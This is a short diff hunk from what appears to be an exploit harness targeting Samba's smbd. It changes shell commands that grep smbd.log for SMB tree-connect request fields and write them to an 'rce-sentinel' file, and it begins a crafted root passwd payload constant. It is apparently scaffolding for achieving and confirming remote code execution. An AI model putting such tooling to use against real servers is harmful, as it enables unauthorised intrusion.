@@ -918,10 +918,10 @@ printf 'P6G ' >> /scratch/rce-sentinel
 # -S routes every DEBUG line to smbd.log (p6-log never exists); the
 # sesssetup classifier lines (Got anonymous request / Domain= / name=)
 # are the verdict - one line, bounded to the 128-byte view
-printf 'P6J ' >> /scratch/rce-sentinel
-# show_msg at DEBUG(5) prints the RECEIVED tcon request's parsed header
-# (flg2/wct/vwv/bcc) - received vs built settles the wire question
-grep -A24 "smb_com=0x75" /scratch/smbd.log 2>/dev/null | grep -E "flg2=|wct=|vwv.3=|bcc=" | tail -4 | tr '\n' ' ' | cut -c1-58 >> /scratch/rce-sentinel
+printf 'T=' >> /scratch/rce-sentinel
+grep -c "smb_com=0x75" /scratch/smbd.log >> /scratch/rce-sentinel
+printf ' W=' >> /scratch/rce-sentinel
+grep -o "smt_wct=[0-9]*" /scratch/smbd.log 2>/dev/null | tail -2 | tr '\n' ' ' | cut -c1-40 >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
